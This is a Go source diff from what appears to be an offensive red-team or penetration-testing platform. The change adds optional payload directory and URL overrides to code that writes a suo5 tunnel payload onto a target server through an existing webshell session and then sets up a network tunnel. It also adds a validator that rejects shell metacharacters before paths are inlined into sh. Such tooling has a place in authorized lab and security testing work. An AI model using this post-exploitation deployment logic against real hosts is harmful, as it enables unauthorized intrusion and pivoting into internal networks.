@@ -45,14 +45,21 @@ const suo5UpWait = 30 * time.Second
 type Suo5PlanOpts struct {
 	TaskID       int64
 	ViaSessionID int64
-	ShellURL     string // 立足点 webshell URL(payload 写同目录、URL 换文件名）
+	ShellURL     string // 立足点 webshell URL（默认据此推导 payload URL：同目录换文件名）
 	SessionKind  string // sess.Kind()(http_php/http_phpcmd/http_jsp/http_aspx/http_*enc)
 	VerifyAddr   string // 决定性验证目标（webshell host:port，宿主自身必可达）
-	PortMin      int
-	PortMax      int
-	UsedPorts    map[int]bool
-	CanListen    func(port int) bool
-	DataDir      string // 平台侧隧道工作目录（日志）
+	// PayloadDir / PayloadURL 是显式覆盖（tunnel_deploy payload_dir / payload_url）：
+	// 会话 cwd 不在 Web 根下（SSTI 动态路由、CGI、反向代理到另一目录）时，默认的
+	// "写到 pwd 并按 webshell URL 访问"必然 404；此时由调用方指明落盘目录与可访问 URL。
+	// 两者可只给其一：只给 PayloadDir → URL 仍按 ShellURL 同目录推导；只给 PayloadURL
+	// → 目录仍按会话 pwd 推导，但 URL 用给定值。
+	PayloadDir string
+	PayloadURL string
+	PortMin    int
+	PortMax    int
+	UsedPorts  map[int]bool
+	CanListen  func(port int) bool
+	DataDir    string // 平台侧隧道工作目录（日志）
 }
 
 // Suo5PayloadFile 按会话类型选 payload 文件名：jsp→suo5.jsp,php（含 phpcmd
@@ -110,6 +117,23 @@ func joinRemotePath(dir, name string) string {
 	return dir + "/" + name
 }
 
+// parseRemoteDir 校验调用方显式给定的目标侧目录：形态须为绝对路径（/… 或 X:\…），
+// 且不含会被内联进 sh 的危险字符——与 parsePwd 对 pwd 回显的约束一致，不能因为
+// 来源是工具参数就放松（工具参数是不可信输入）。纯函数。
+func parseRemoteDir(dir string) error {
+	dir = strings.TrimSpace(dir)
+	if dir == "" {
+		return fmt.Errorf("目录为空")
+	}
+	if strings.ContainsAny(dir, "'\"`$;") {
+		return fmt.Errorf("目录含危险字符，拒绝内联： %q", dir)
+	}
+	if !strings.HasPrefix(dir, "/") && !strings.Contains(dir, `:\`) {
+		return fmt.Errorf("目录形态无法识别（须为绝对路径）： %q", dir)
+	}
+	return nil
+}
+
 // parsePwd 从 pwd 回显取目标侧工作目录（首行非空），并拒绝要内联进 sh 的危险
 // 字符（引号/反引号/$/分号）。纯函数。
 func parsePwd(out string) (string, error) {
@@ -160,6 +184,14 @@ func PlanSuo5(o *Suo5PlanOpts) (*Plan, error) {
 	if err != nil {
 		return nil, err
 	}
+	if u := strings.TrimSpace(o.PayloadURL); u != "" {
+		// 显式 URL 覆盖：会话 cwd 与 Web 根不同时，按 webshell URL 推导必然 404。
+		// 与 Suo5PayloadURL 同一口径校验（url.Parse 对 "not a url" 不报错，须查 scheme/host）。
+		if pu, err := urlpkg.Parse(u); err != nil || pu.Scheme == "" || pu.Host == "" {
+			return nil, fmt.Errorf("payload_url 非法（须为含协议与主机的完整 URL）: %q", u)
+		}
+		payloadURL = u
+	}
 	port, err := AllocatePort(o.PortMin, o.PortMax, o.UsedPorts, o.CanListen)
 	if err != nil {
 		return nil, err
@@ -182,6 +214,7 @@ func PlanSuo5(o *Suo5PlanOpts) (*Plan, error) {
 		VerifyAddr:   o.VerifyAddr,
 		PayloadFile:  file,
 		PayloadName:  name,
+		PayloadDir:   strings.TrimRight(strings.TrimSpace(o.PayloadDir), "/\\"),
 		PayloadURL:   payloadURL,
 	}
 	p.ServerArgs = Suo5Args(payloadURL, port, user, pass)
@@ -229,19 +262,25 @@ func (m *Manager) deploySuo5(ctx context.Context, p *Plan) (*db.TunnelRecord, er
 
 // deploySuo5Into 按层推进，每层成功即落台账（供断链重拉）。
 func (m *Manager) deploySuo5Into(ctx context.Context, id int64, sess session.Session, p *Plan) error {
-	// 层 1：目标侧定位 webshell 所在目录（会话 cwd 即马的目录）并以随机名写入
-	// payload(session.WriteFile 内部二进制安全分块）。
+	// 层 1：目标侧定位 payload 落盘目录并以随机名写入 payload（session.WriteFile 内部
+	// 二进制安全分块）。默认取会话 cwd（= webshell 所在目录）；调用方显式给了
+	// payload_dir 时直接用它（会话 cwd 不在 Web 根下的靶场，pwd 推导会写到访问不到的位置）。
 	data, err := os.ReadFile(filepath.Join(m.suo5PayloadsDir, p.PayloadFile))
 	if err != nil {
 		return fmt.Errorf("层 payload_write: 读本地 payload 失败： %w", err)
 	}
-	stdout, _, err := sess.Exec(ctx, "pwd", probeTimeout)
-	if err != nil {
-		return fmt.Errorf("层 payload_write: 目标侧定位目录失败： %w", err)
-	}
-	dir, err := parsePwd(stdout)
-	if err != nil {
-		return fmt.Errorf("层 payload_write: %w", err)
+	dir := strings.TrimSpace(p.PayloadDir)
+	if dir == "" {
+		stdout, _, err := sess.Exec(ctx, "pwd", probeTimeout)
+		if err != nil {
+			return fmt.Errorf("层 payload_write: 目标侧定位目录失败： %w", err)
+		}
+		dir, err = parsePwd(stdout)
+		if err != nil {
+			return fmt.Errorf("层 payload_write: %w", err)
+		}
+	} else if err := parseRemoteDir(dir); err != nil {
+		return fmt.Errorf("层 payload_write: payload_dir 非法： %w", err)
 	}
 	p.PayloadPath = joinRemotePath(dir, p.PayloadName)
 	if err := sess.WriteFile(ctx, p.PayloadPath, data); err != nil {
